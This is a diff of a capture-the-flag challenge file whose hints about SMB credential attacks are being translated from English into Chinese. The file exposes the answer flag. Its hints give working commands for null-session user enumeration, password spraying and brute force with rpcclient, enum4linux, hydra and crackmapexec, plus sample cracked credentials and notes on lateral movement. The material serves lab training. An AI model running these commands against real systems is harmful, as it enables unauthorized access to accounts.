@@ -23,37 +23,37 @@ flag: "OCR{smb_3num_brut3}"
 
 hints:
   - text: |
-      **Combined enumeration and brute force** represents a complete SMB attack chain. This two-phase approach first discovers valid usernames, then tests passwords against those accounts.
+      **枚举与暴力破解相结合**构成了一条完整的 SMB 攻击链。这种分两阶段的思路先发现有效用户名，再针对这些账户测试密码。
 
-      **Attack chain phases:**
-      1. **Phase 1 - Enumeration**: Discover valid usernames
-      2. **Phase 2 - Brute force**: Test passwords against enumerated users
+      **攻击链阶段：**
+      1. **阶段 1 - 枚举**：发现有效用户名
+      2. **阶段 2 - 暴力破解**：针对枚举出的用户测试密码
 
-      **Why this combination is powerful:**
-      - **Valid targets**: No wasted attempts on non-existent users
-      - **Efficiency**: Focus efforts on real accounts
-      - **Higher success rate**: Both username and password are tested
-      - **Real-world scenario**: Mimics actual attacker workflow
-      - **Comprehensive assessment**: Tests both enum and auth security
+      **这种组合为何强大：**
+      - **目标有效**：不会在并不存在的用户上浪费尝试
+      - **效率**：把精力集中在真实账户上
+      - **更高成功率**：用户名与密码都经过测试
+      - **贴近实战**：模拟攻击者的真实工作流程
+      - **评估全面**：同时检验枚举与身份验证两方面的安全性
 
-      This demonstrates the full credential attack lifecycle.
+      这展示了完整的凭据攻击生命周期。
     unlock_after_minutes: 0
 
   - text: |
-      **Phase 1: Username enumeration** provides valid targets for brute forcing:
+      **阶段 1：用户名枚举**为暴力破解提供有效目标：
 
-      **Enumeration methods review:**
-      - **Null session RPC**: `rpcclient -U "" -N target`
-      - **enum4linux**: `enum4linux -U target`
-      - **SMB user enum**: Various NSE scripts
+      **枚举方法回顾：**
+      - **空会话 RPC**：`rpcclient -U "" -N target`
+      - **enum4linux**：`enum4linux -U target`
+      - **SMB 用户枚举**：各类 NSE 脚本
 
-      **What to extract:**
-      - Valid usernames from enumdomusers
-      - User RIDs (500 = Administrator)
-      - Account descriptions
-      - Account status
+      **需要提取的信息：**
+      - 来自 enumdomusers 的有效用户名
+      - 用户的 RID（500 = Administrator）
+      - 账户描述
+      - 账户状态
 
-      **Creating username list:**
+      **生成用户名列表：**
       ```bash
       # Using rpcclient
       rpcclient -U "" -N target -c 'enumdomusers' | cut -d '[' -f 2 | cut -d ']' -f 1 > users.txt
@@ -62,42 +62,42 @@ hints:
       enum4linux -U target | grep "user:" | cut -d '[' -f 2 | cut -d ']' -f 1 > users.txt
       ```
 
-      Having a valid username list dramatically improves brute force success rates.
+      拥有有效的用户名列表能显著提高暴力破解的成功率。
     unlock_after_minutes: 5
 
   - text: |
-      **Phase 2: Password brute force** tests discovered usernames:
+      **阶段 2：密码暴力破解**针对已发现的用户名进行测试：
 
-      **Brute force strategies:**
+      **暴力破解策略：**
 
-      **Strategy 1: Password spraying (recommended)**
-      - Test one password against all enumerated users
-      - Avoids account lockout
-      - Example: Test "Password123" against 50 users
+      **策略 1：密码喷洒（推荐）**
+      - 用一个密码去测试所有已枚举用户
+      - 可避免触发账户锁定
+      - 示例：用 "Password123" 测试 50 个用户
 
-      **Strategy 2: Targeted brute force**
-      - Focus on high-value accounts (Administrator, admin)
-      - Use smaller, targeted wordlists
-      - Monitor for lockout
+      **策略 2：定向暴力破解**
+      - 聚焦高价值账户（Administrator、admin）
+      - 使用规模更小的定向字典
+      - 监控是否触发锁定
 
-      **Strategy 3: Credential stuffing**
-      - Test username=password combinations first
-      - Often successful on lazy configurations
-      - Quick initial check
+      **策略 3：凭据填充**
+      - 先测试用户名=密码的组合
+      - 在配置疏忽的环境里往往奏效
+      - 可作为快速的第一轮检查
 
-      **Workflow:**
-      1. Save enumerated usernames to file
-      2. Create or select password wordlist
-      3. Configure hydra/crackmapexec
-      4. Launch password spray
-      5. Document successful credentials
-      6. Test authenticated access
+      **工作流程：**
+      1. 将枚举到的用户名保存到文件
+      2. 创建或选择合适的密码字典
+      3. 配置 hydra/crackmapexec
+      4. 发起密码喷洒
+      5. 记录成功的凭据
+      6. 验证认证后的访问
 
-      Password spraying is safest as it distributes attempts across many accounts.
+      密码喷洒最安全，因为它把尝试分散到多个账户上。
     unlock_after_minutes: 10
 
   - text: |
-      **Hydra with enumerated usernames:**
+      **配合已枚举用户名使用 Hydra：**
 
       ```bash
       # Single password against multiple users (password spray)
@@ -110,15 +110,15 @@ hints:
       hydra -L users.txt -e nsr smb://target
       ```
 
-      **Hydra flags explained:**
-      - `-L users.txt`: Username list (enumerated)
-      - `-P passwords.txt`: Password wordlist
-      - `-e nsr`: Additional tests
-        - `n`: null password
-        - `s`: username as password
-        - `r`: reversed username as password
+      **Hydra 参数说明：**
+      - `-L users.txt`：用户名列表（枚举所得）
+      - `-P passwords.txt`：密码字典
+      - `-e nsr`：附加测试
+        - `n`：空密码
+        - `s`：用户名作为密码
+        - `r`：用户名反转作为密码
 
-      **Crackmapexec with enumeration:**
+      **配合枚举使用 Crackmapexec：**
       ```bash
       # Enumerate users first
       crackmapexec smb target -u '' -p '' --users > users.txt
@@ -128,28 +128,28 @@ hints:
       crackmapexec smb target -u users.txt -p passwords.txt
       ```
 
-      **Password spraying with crackmapexec:**
+      **用 crackmapexec 做密码喷洒：**
       ```bash
       crackmapexec smb target -u users.txt -p 'Password123' --continue-on-success
       ```
 
-      The `--continue-on-success` flag tests all users even after finding valid credentials.
+      `--continue-on-success` 参数会在找到有效凭据后继续测试所有用户。
     unlock_after_minutes: 15
 
   - text: |
-      To perform combined enumeration and brute force on FinanceCorp:
+      要在 FinanceCorp 上完成枚举与暴力破解的组合攻击：
 
-      **Step 1: Enumerate usernames**
+      **步骤 1：枚举用户名**
       ```bash
       rpcclient -U "" -N <target> -c 'enumdomusers' | grep -oP 'user:\[\K[^\]]+' > users.txt
       ```
 
-      Or using enum4linux:
+      或者使用 enum4linux：
       ```bash
       enum4linux -U <target> | grep "user:" | cut -d '[' -f 2 | cut -d ']' -f 1 > users.txt
       ```
 
-      **Step 2: Create password list**
+      **步骤 2：创建密码字典**
       ```bash
       cat > passwords.txt <<EOF
       password
@@ -160,28 +160,28 @@ hints:
       EOF
       ```
 
-      **Step 3: Password spray**
+      **步骤 3：密码喷洒**
       ```bash
       hydra -L users.txt -P passwords.txt smb://<target> -t 2
       ```
 
-      **Alternative: Test username=password first**
+      **替代方案：先测试用户名=密码**
       ```bash
       hydra -L users.txt -e nsr smb://<target>
       ```
 
-      **Using crackmapexec:**
+      **使用 crackmapexec：**
       ```bash
       crackmapexec smb <target> -u users.txt -p passwords.txt
       ```
 
-      This complete workflow demonstrates the full attack chain from enumeration to authentication.
+      这条完整流程展示了从枚举到身份验证的整条攻击链。
     unlock_after_minutes: 20
 
   - text: |
-      Combined enumeration and brute force output:
+      枚举与暴力破解组合攻击的输出：
 
-      **Phase 1: Enumeration**
+      **阶段 1：枚举**
       ```bash
       $ rpcclient -U "" -N <target_ip> -c 'enumdomusers'
       user:[Administrator] rid:[0x1f4]
@@ -198,7 +198,7 @@ hints:
       backup
       ```
 
-      **Phase 2: Brute force**
+      **阶段 2：暴力破解**
       ```bash
       $ hydra -L users.txt -P passwords.txt smb://<target_ip>
       Hydra v9.5 starting...
@@ -209,21 +209,21 @@ hints:
       2 of 1 target successfully completed, 2 valid passwords found
       ```
 
-      **What to document:**
-      1. Number of enumerated users
-      2. Enumeration method used
-      3. Valid credentials discovered
-      4. Success rate (credentials found / users tested)
-      5. Time taken for complete attack chain
+      **需要记录的内容：**
+      1. 枚举到的用户数量
+      2. 使用的枚举方法
+      3. 发现的有效凭据
+      4. 成功率（找到的凭据数 / 测试的用户数）
+      5. 完成整条攻击链所耗时间
 
-      **Next steps:**
-      - Verify credentials: `smbclient -L //<target> -U admin%admin`
-      - Access shares with valid credentials
-      - Enumerate files and directories
-      - Document privilege levels
-      - Test for lateral movement opportunities
+      **后续步骤：**
+      - 验证凭据：`smbclient -L //<target> -U admin%admin`
+      - 使用有效凭据访问共享
+      - 枚举文件与目录
+      - 记录权限级别
+      - 测试横向移动的机会
 
-      The flag is accessible after successfully completing both enumeration and brute force phases. Enumerate users first, then brute force passwords against the discovered accounts.
+      成功完成枚举与暴力破解两个阶段后即可访问 Flag。先枚举用户，再针对已发现的账户暴力破解密码。
     unlock_after_minutes: 25
 workbook: "wiki/range/winpt/CH03_SMB_Credential_Attacks/04_Username_Enumeration_and_Brute_Force/"
 
